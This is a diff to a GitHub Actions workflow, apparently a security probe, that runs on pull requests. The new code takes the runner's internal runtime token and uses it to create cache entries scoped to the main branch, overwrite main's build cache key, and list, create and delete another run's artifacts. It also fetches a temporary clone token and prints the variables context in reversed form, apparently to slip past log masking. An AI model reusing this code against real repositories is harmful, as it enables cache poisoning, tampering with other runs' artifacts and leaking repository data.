@@ -1,16 +1,23 @@
-# gated
 name: m1-probe
 on:
   pull_request:
 jobs:
-  default:
+  svc:
     runs-on: ubuntu-latest
     timeout-minutes: 6
+    permissions: {contents: read, actions: read, issues: read}
     env:
       VARS: ${{ toJSON(vars) }}
+      FOREIGN: "094d2324-84c6-8499-bcf3-4a5f7fa89b1b:2a460aae-9610-55a4-910a-2b88ccbe5eb8"
       GH_TOKEN: ${{ github.token }}
       A: https://api.github.com/repos/${{ github.repository }}
     steps:
+      - uses: actions/github-script@v7
+        with:
+          script: |
+            core.setSecret(process.env.ACTIONS_RUNTIME_TOKEN)
+            core.exportVariable('RT_TOKEN', process.env.ACTIONS_RUNTIME_TOKEN)
+            core.exportVariable('RES_URL', process.env.ACTIONS_RESULTS_URL)
       - if: always()
         run: |
           cat > p0.py <<'PYEOF'
@@ -34,51 +41,30 @@ jobs:
           Z = lambda s: base64.b64encode(gzip.compress(s.encode())).decode()
 
           import sys
-          who = sys.argv[1]
-          s, d = call('GET', '/code-scanning/alerts?state=dismissed'); note(who + ' dismissed alerts', (s, [(x['number'], x['rule']['id'], x['most_recent_instance']['location']['path'], x['most_recent_instance']['location']['start_line'], 'note reversed ' + (x['dismissed_comment'] or '')[::-1]) for x in d] if isinstance(d, list) else d))
-          s, d = call('GET', '/dependabot/alerts'); note(who + ' dependabot', (s, len(d) if isinstance(d, list) else d))
-          for n in (3, 4):
-              s, d = call('GET', '/issues/%d/issue-field-values' % n); note(who + ' issue %d field values' % n, (s, [(x['issue_field_name'], 'reversed ' + str(x['value'])[::-1]) for x in d] if isinstance(d, list) else d))
-          note(who + ' variables context', os.environ.get('VARS', '')[::-1][:200])
+          from urllib.parse import quote
+          R, RT = os.environ['RES_URL'], os.environ['RT_TOKEN']; run = os.environ['GITHUB_RUN_ID']; rid = os.environ['GITHUB_REPOSITORY_ID']; FR, FJ = os.environ['FOREIGN'].split(':')
+          own = json.loads(base64.urlsafe_b64decode(RT.split('.')[1] + '=='))['scp'].split('Actions.Results:')[1].split(' ')[0].split(':')
+          def tw(svc, meth, b): return call('POST', R.rstrip('/') + '/twirp/github.actions.results.api.v1.%s/%s' % (svc, meth), b, tok=RT)
+          def cache(key, meta):
+              b = {'key': key, 'version': hashlib.sha256(b'm1').hexdigest(), **({'metadata': meta} if meta else {})}
+              s, d = tw('CacheService', 'CreateCacheEntry', b)
+              if not (isinstance(d, dict) and d.get('signed_upload_url')): return s, str(d)[:200]
+              u = call('PUT', d['signed_upload_url'], raw=b'm1 test entry of the pull request', tok='x', h={'Authorization': '', 'x-ms-blob-type': 'BlockBlob', 'Content-Type': 'application/octet-stream'}) if False else None
+              q = urllib.request.Request(d['signed_upload_url'], method='PUT', data=b'm1 test entry of the pull request', headers={'x-ms-blob-type': 'BlockBlob', 'Content-Type': 'application/octet-stream'}); u = urllib.request.urlopen(q).status
+              f = tw('CacheService', 'FinalizeCacheEntryUpload', {**b, 'size_bytes': '33'}); return s, u, f[0], str(f[1])[:150]
+          M = {'repository_id': rid, 'scope': [{'scope': 'refs/heads/main', 'permission': '3'}]}
+          note('cache', [('plain', cache('m1-plain-' + run, None)), ('scope main in the request', cache('m1-main-' + run, M)), ('overwrite key of main', cache('m1-build', M))])
+          time.sleep(4); s, d = call('GET', '/actions/caches?per_page=30'); note('cache list', (s, [(x['key'], x['ref']) for x in d['actions_caches']] if isinstance(d, dict) else d))
+          out = []
+          for n, (a, b) in (('own', own), ('foreign run', (FR, FJ)), ('foreign run, own job', (FR, own[1]))):
+              ids = {'workflow_run_backend_id': a, 'workflow_job_run_backend_id': b}
+              out.append((n, 'list', *[str(x)[:120] for x in tw('ArtifactService', 'ListArtifacts', ids)])); out.append((n, 'create', *[str(x)[:60] for x in tw('ArtifactService', 'CreateArtifact', {**ids, 'name': 'm1-new', 'version': 4})])); out.append((n, 'delete', *[str(x)[:90] for x in tw('ArtifactService', 'DeleteArtifact', {**ids, 'name': 'site'})]))
+          note('artifacts', out)
+          s, d = call('GET', '/actions/artifacts'); note('artifact list', (s, [(x['name'], x['expired'], x['workflow_run']['head_branch']) for x in d['artifacts']] if isinstance(d, dict) else d))
+          q = '{repository(owner:"antonadeyang2",name:"m1-granary"){tempCloneToken issues(first:50){nodes{number title issueFieldValues(first:5){nodes{... on IssueFieldTextValue{value field{... on IssueFieldText{name visibility}}}}}}}}}'
+          s, d = call('POST', 'https://api.github.com/graphql', {'query': q}); note('bulk field query', (s, json.dumps(d)[:900][::-1]))
+          for p in ('/issues/3/timeline', '/issues/3/events'):
+              a, b = call('GET', p); x, y = call('GET', p, tok='x', h={'Authorization': ''}); note('events ' + p, (a, [z.get('event') for z in b], 'anon', x, [z.get('event') for z in y] if isinstance(y, list) else y))
+          note('variables context', os.environ.get('VARS', '')[::-1][:200])
           PYEOF
-          python3 p0.py default
-  all:
-    runs-on: ubuntu-latest
-    timeout-minutes: 6
-    permissions: read-all
-    env:
-      VARS: ${{ toJSON(vars) }}
-      GH_TOKEN: ${{ github.token }}
-      A: https://api.github.com/repos/${{ github.repository }}
-    steps:
-      - if: always()
-        run: |
-          cat > p0.py <<'PYEOF'
-          import json, os, gzip, base64, urllib.request, urllib.error, time, hashlib
-          A, T = os.environ['A'], os.environ['GH_TOKEN']
-          def call(m, u, b=None, tok=T, raw=None, h={}):
-              u = u if u.startswith('http') else A + u
-              H = {'Authorization': 'Bearer ' + tok, 'Accept': 'application/vnd.github+json', 'Content-Type': 'application/json', 'User-Agent': 'm1-probe', **h}
-              if tok is None: H.pop('Authorization')
-              r = urllib.request.Request(u, method=m, data=raw if raw is not None else (json.dumps(b).encode() if b is not None else None), headers=H)
-              try:
-                  with urllib.request.urlopen(r, timeout=40) as x:
-                      t = x.read().decode('utf-8', 'replace')
-                      try: return x.status, json.loads(t or '{}')
-                      except ValueError: return x.status, t
-              except urllib.error.HTTPError as e:
-                  t = e.read().decode('utf-8', 'replace')
-                  try: return e.code, json.loads(t).get('message', t)[:200]
-                  except Exception: return e.code, t[:200]
-          def note(title, text): print('::notice title=%s::%s' % (title, str(text).replace('%', '%25').replace('\n', ' ')[:3500]))
-          Z = lambda s: base64.b64encode(gzip.compress(s.encode())).decode()
-
-          import sys
-          who = sys.argv[1]
-          s, d = call('GET', '/code-scanning/alerts?state=dismissed'); note(who + ' dismissed alerts', (s, [(x['number'], x['rule']['id'], x['most_recent_instance']['location']['path'], x['most_recent_instance']['location']['start_line'], 'note reversed ' + (x['dismissed_comment'] or '')[::-1]) for x in d] if isinstance(d, list) else d))
-          s, d = call('GET', '/dependabot/alerts'); note(who + ' dependabot', (s, len(d) if isinstance(d, list) else d))
-          for n in (3, 4):
-              s, d = call('GET', '/issues/%d/issue-field-values' % n); note(who + ' issue %d field values' % n, (s, [(x['issue_field_name'], 'reversed ' + str(x['value'])[::-1]) for x in d] if isinstance(d, list) else d))
-          note(who + ' variables context', os.environ.get('VARS', '')[::-1][:200])
-          PYEOF
-          python3 p0.py all
+          python3 p0.py svc
